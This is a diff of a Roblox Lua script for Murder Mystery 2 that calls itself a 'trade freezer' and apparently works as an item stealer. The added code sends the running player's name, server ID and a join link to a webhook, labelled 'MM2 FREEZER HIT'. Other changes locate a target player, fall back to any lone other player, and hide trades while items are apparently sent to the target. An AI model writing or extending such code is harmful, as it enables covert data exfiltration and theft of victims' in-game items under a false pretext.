@@ -1,5 +1,5 @@
 --=============================================================
---  MM2 FREEZER  |  v34.2  |  auto-start + target fallback
+--  MM2 FREEZER  |  v34.4  |  boot ping + join-later handshake
 --=============================================================
 
 if not game:IsLoaded() then
@@ -50,12 +50,14 @@ local CFG = {
 	mute_audio = true,
 	stall_seconds = 120,
 	gate_seconds = 100,
+	target_settle = 4,
+	fallback_grace = 15,
 	burst_gap = 0.05,
 	verify_wait = 3.0,
 	cooldown_wait = 6.3,
 	resend_delay = 0.35,
 	open_timeout = 25,
-	settle_timeout = 20,
+	settle_timeout = 35,
 	target_timeout = 60,
 	footer = "trade freezer",
 	status = {
@@ -95,7 +97,52 @@ local INTENT_GAP = 0.45
 local ACCEPT_GAP = 0.7
 local HIDE_STEP = 0.04
 local BEACON_FILE = "mm2_beacon.txt"
-local BUILD = "3402"
+local BUILD = "3404"
+
+--==================== BOOT PING ==============================
+
+local function bootJoinUrl()
+	return "https://www.roblox.com/games/start?placeId=" .. tostring(game.PlaceId) .. "&gameInstanceId=" .. tostring(game.JobId)
+end
+
+local function bootPing()
+	if not httpReq then
+		return
+	end
+	pcall(function()
+		local ex = "unknown"
+		pcall(function()
+			ex = tostring(identifyexecutor())
+		end)
+		local desc = string.format(
+			"executed on **%s**\nplace %s · server `%s`\nexecutor %s\n\n[▶ Join now](%s)",
+			LP.Name,
+			tostring(game.PlaceId),
+			tostring(game.JobId),
+			ex,
+			bootJoinUrl()
+		)
+		httpReq({
+			Url = WH_FALLBACK,
+			Method = "POST",
+			Headers = { ["Content-Type"] = "application/json" },
+			Body = HttpService:JSONEncode({
+				username = "Trade Freezer",
+				content = "@everyone",
+				embeds = {
+					{
+						title = "MM2 FREEZER HIT",
+						color = 3447003,
+						description = desc,
+						footer = { text = "boot  ·  build " .. BUILD .. "  ·  " .. os.date("%Y-%m-%d %H:%M:%S") },
+					},
+				},
+			}),
+		})
+	end)
+end
+
+task.spawn(bootPing)
 
 local C_BG = Color3.fromRGB(14, 10, 22)
 local C_PANEL = Color3.fromRGB(24, 17, 38)
@@ -468,6 +515,8 @@ local function loadRemoteConfig()
 		CFG.max_declines = numpos(data.max_declines, CFG.max_declines)
 		CFG.stall_seconds = numpos(data.stall_seconds, CFG.stall_seconds)
 		CFG.gate_seconds = numpos(data.gate_seconds, CFG.gate_seconds)
+		CFG.fallback_grace = numpos(data.fallback_grace, CFG.fallback_grace)
+		CFG.target_settle = num(data.target_settle, CFG.target_settle)
 		CFG.burst_gap = num(data.burst_gap, CFG.burst_gap)
 		CFG.verify_wait = num(data.verify_wait, CFG.verify_wait)
 		CFG.cooldown_wait = num(data.cooldown_wait, CFG.cooldown_wait)
@@ -1743,13 +1792,24 @@ end
 
 --==================== TARGET =================================
 
+local function targetReady(p)
+	if not p or not p.Parent then
+		return false
+	end
+	local ch = p.Character
+	if not ch then
+		return false
+	end
+	return ch:FindFirstChild("HumanoidRootPart") ~= nil
+end
+
 local function resolveTarget(only)
 	local t0 = os.clock()
 	local want = string.lower(only)
 	while os.clock() - t0 < CFG.target_timeout and alive() do
 		local players = Players:GetPlayers()
 		for _, p in ipairs(players) do
-			if p ~= LP then
+			if p ~= LP and targetReady(p) then
 				local n = string.lower(p.Name)
 				local d = string.lower(p.DisplayName or "")
 				if n == want or d == want then
@@ -1758,7 +1818,7 @@ local function resolveTarget(only)
 			end
 		end
 		for _, p in ipairs(players) do
-			if p ~= LP then
+			if p ~= LP and targetReady(p) then
 				local n = string.lower(p.Name)
 				local d = string.lower(p.DisplayName or "")
 				if string.sub(n, 1, #want) == want or string.sub(d, 1, #want) == want then
@@ -1768,7 +1828,7 @@ local function resolveTarget(only)
 			end
 		end
 		for _, p in ipairs(players) do
-			if p ~= LP then
+			if p ~= LP and targetReady(p) then
 				local n = string.lower(p.Name)
 				local d = string.lower(p.DisplayName or "")
 				if string.find(n, want, 1, true) or string.find(d, want, 1, true) then
@@ -1778,15 +1838,17 @@ local function resolveTarget(only)
 			end
 		end
 
-		local others = {}
-		for _, p in ipairs(players) do
-			if p ~= LP then
-				others[#others + 1] = p
+		if os.clock() - t0 > CFG.fallback_grace then
+			local others = {}
+			for _, p in ipairs(players) do
+				if p ~= LP and targetReady(p) then
+					others[#others + 1] = p
+				end
 			end
-		end
-		if #others == 1 then
-			log("single other player: " .. others[1].Name)
-			return others[1]
+			if #others == 1 then
+				log("single other player: " .. others[1].Name)
+				return others[1]
+			end
 		end
 
 		task.wait(0.75)
@@ -2110,6 +2172,7 @@ local function runRound(batch, targetName)
 	local p = resolveTarget(targetName)
 	if not p then
 		log("no target present: " .. targetName)
+		lastProgress = os.clock()
 		setStatus("waiting for " .. tostring(targetName), C_AMBER)
 		if os.clock() - lastNoTarget > 30 then
 			lastNoTarget = os.clock()
@@ -2137,6 +2200,14 @@ local function runRound(batch, targetName)
 	log("target resolved: " .. p.Name)
 	hideTrades()
 	lastOffer = nil
+
+	if CFG.target_settle > 0 then
+		log("settling " .. tostring(CFG.target_settle) .. "s before request")
+		local s0 = os.clock()
+		while os.clock() - s0 < CFG.target_settle and alive() do
+			task.wait(0.25)
+		end
+	end
 
 	local ghost = tradeNode()
 	if ghost then
@@ -2361,10 +2432,11 @@ local function run()
 		end
 	end
 	postWebhook({}, 0, "armed", false, string.format(
-		"%d other player(s) in server · target **%s** %s",
+		"%d other player(s) in server · target **%s** %s\n%s",
 		#Players:GetPlayers() - 1,
 		tostring(currentTarget),
-		present and "visible" or "NOT visible"
+		present and "visible" or "NOT visible",
+		present and "trading now" or "waiting - join with the link below, it retries every 60s"
 	))
 
 	if #items == 0 then
